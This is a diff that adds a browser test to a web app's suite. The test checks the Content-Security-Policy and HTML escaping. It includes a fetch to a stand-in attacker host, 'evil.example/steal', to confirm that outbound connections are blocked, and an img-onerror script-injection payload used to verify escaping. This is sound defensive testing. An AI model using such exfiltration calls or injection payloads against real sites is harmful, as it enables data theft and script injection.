@@ -324,6 +324,21 @@ def t_pin_lock(pg):
       const h=await pinHash('1234');const ok=await pinTry('1234',h);return [lk,ok,localStorage.getItem('pinlock')]}""")
     assert r == [False, True, '', True, False, True, True, True, '{}'], r
 
+@test('الحماية: CSP موجودة وبتمنع الاتصال بمواقع غريبة، والأسماء والأرقام بتنعرض كنص مش ككود')
+def t_csp_escape(pg):
+    r = pg.evaluate("""async()=>{const out=[];const m=document.querySelector('meta[http-equiv="Content-Security-Policy"]');
+      out.push(!!m&&/connect-src [^;]*supabase\\.co/.test(m.content)&&/object-src 'none'/.test(m.content));
+      let vio='';document.addEventListener('securitypolicyviolation',ev=>{vio=ev.violatedDirective},{once:true});
+      try{await fetch('https://evil.example/steal')}catch(x){}await new Promise(r=>setTimeout(r,200));out.push(vio);
+      out.push(e(`<a href='x' onclick="y">&`));
+      window.__x=0;const p=pinVerify('رمز <img src=x onerror="window.__x=1">',{h:'zz',n:4});await new Promise(r=>setTimeout(r,300));
+      const h3=document.querySelector('#pp h3');out.push(!!h3&&!h3.querySelector('img')&&h3.textContent.includes('<img'),window.__x);document.querySelector('#pp [data-k=cancel]').click();await p;
+      put('clients','0791234567',{name:'سامي',phone:'0791234567',ts:Date.now()});V.li=true;
+      const t=T.find(t=>/عملاء|clients|cust/.test(t[0]+t[1]));V.tab=t?t[0]:V.tab;render(true);
+      const b=document.querySelector('[data-a=cldel]');out.push(b?b.getAttribute('data-id'):'no-btn');
+      return out}""")
+    assert r == [True, 'connect-src', '&lt;a href=&#39;x&#39; onclick=&quot;y&quot;&gt;&amp;', True, 0, '0791234567'], r
+
 def main():
     res = []
     with sync_playwright() as p:
